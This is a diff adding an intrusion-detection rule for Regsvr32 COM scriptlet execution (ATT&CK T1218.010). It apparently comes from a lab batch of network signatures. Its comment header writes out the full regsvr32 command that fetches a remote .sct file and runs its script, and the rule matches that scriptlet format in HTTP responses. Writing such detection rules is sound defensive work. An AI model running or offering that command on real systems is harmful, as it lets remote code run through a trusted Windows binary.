@@ -1,0 +1,8 @@
+# T1218.010-System_Binary_Proxy_Execution-TLS  (sid 1092526)  CLEARTEXT VARIANT
+# Attack: regsvr32.exe /s /n /u /i:http://host/file.sct scrobj.dll fetches a remote COM scriptlet (.sct) and runs its embedded script, proxying execution through a signed Windows binary.
+# Signal: HTTP server to client, response body holding an XML scriptlet element followed by a registration element (the COM scriptlet format scrobj.dll loads); distinctive because ordinary web responses do not serve Windows Script Component registration XML.
+# Sources: https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/ (regsvr32 /i:{REMOTEURL:.sct} scrobj.dll); https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.010/src/RegSvr32.sct (scriptlet layout); detection: none found
+# References: ATT&CK T1218.010; CAPEC none found; CVE none found
+# Scope: the dataset row says TLS; over TLS only the SNI is visible, so this rule covers the cleartext HTTP fetch only and is not expected to fire on a TLS capture.
+# Lab: examples/2026-12-06-attack-us26-batch3/lab/shared/G3/g3-http-c2
+alert http any any -> any any (msg:"LOCAL-G3 T1218.010 Regsvr32 COM scriptlet (.sct) served over HTTP"; flow:established,to_client; file.data; content:"<scriptlet"; nocase; fast_pattern; content:"<registration"; nocase; distance:0; classtype:trojan-activity; reference:url,attack.mitre.org/techniques/T1218/010/; metadata:mitre_technique_id T1218.010; sid:1092526; rev:1;)
